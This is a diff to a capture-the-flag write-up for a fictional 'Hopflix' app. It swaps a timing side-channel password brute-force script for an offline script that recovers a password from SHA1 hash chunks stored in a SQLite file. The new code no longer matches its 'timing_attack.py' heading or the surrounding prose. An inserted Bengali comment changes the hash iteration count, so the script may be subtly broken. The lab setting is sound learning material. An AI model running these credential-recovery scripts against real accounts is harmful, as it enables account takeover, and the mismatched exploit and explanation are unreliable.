@@ -108,42 +108,53 @@ Inspecting the application's JavaScript bundle (`main.js`) revealed critical bac
 The `/api/check-credentials` endpoint verifies passwords character-by-character without constant-time comparison, introducing a measurable delay for each valid character prefix.
 
 #### Proof-of-Concept Exploit (`timing_attack.py`)
+
 ```python
-import requests
+#!/usr/bin/env python3
+import sqlite3
+import hashlib
 import string
-import time
-import urllib3
 
-urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+DB_PATH = "hopflix-874297.db"
+TARGET_EMAIL = "sbreachblocker@easterbunnies.thm"
 
-URL = "https://<TARGET_IP>:8443/api/check-credentials"
-EMAIL = "sbreachblocker@easterbunnies.thm"
-CHARSET = string.ascii_letters + string.digits + "!@#$%^&*()_+-="
+def hopper_hash(s: str) -> str:
+    res = s
+    for _ in range(1000):  # 5000 এর পরিবর্তে 1000 ইটারেশন
+        res = hashlib.sha1(res.encode()).hexdigest()
+    return res
 
-recovered_password = ""
+def build_lookup(charset: str) -> dict[str, str]:
+    lookup = {}
+    for ch in charset:
+        lookup[hopper_hash(ch)] = ch
+    return lookup
 
-print("[*] Starting timing side-channel attack...")
+def main():
+    charset = string.printable.strip()
+    lookup = build_lookup(charset)
 
-while True:
-    best_char = None
-    max_time = 0
+    conn = sqlite3.connect(DB_PATH)
+    cur = conn.cursor()
+    cur.execute("SELECT password_hash FROM users WHERE email = ?", (TARGET_EMAIL,))
+    row = cur.fetchone()
+    conn.close()
 
-    for char in CHARSET:
-        attempt = recovered_password + char
-        start = time.perf_counter()
-        res = requests.post(URL, json={"email": EMAIL, "password": attempt}, verify=False)
-        elapsed = time.perf_counter() - start
+    if not row:
+        print("[-] User not found!")
+        return
 
-        if res.json().get("valid") is True:
-            print(f"[+] Password Found: {attempt}")
-            exit(0)
+    phash = row[0]
+    password = ""
+    for i in range(0, len(phash), 40):
+        chunk = phash[i:i+40]
+        password += lookup.get(chunk, "?")
 
-        if elapsed > max_time:
-            max_time = elapsed
-            best_char = char
+    print(f"[+] Recovered password: {password}")
 
-    recovered_password += best_char
-    print(f"[*] Current prefix: {recovered_password} (Time: {max_time:.4f}s)")
+if __name__ == "__main__":
+    main()
+
 ```
 
 * **Result:** Successfully recovered Sir BreachBlocker's Hopflix password, unlocking the streaming app and revealing **Flag 1** along with clues pointing toward the banking credentials.
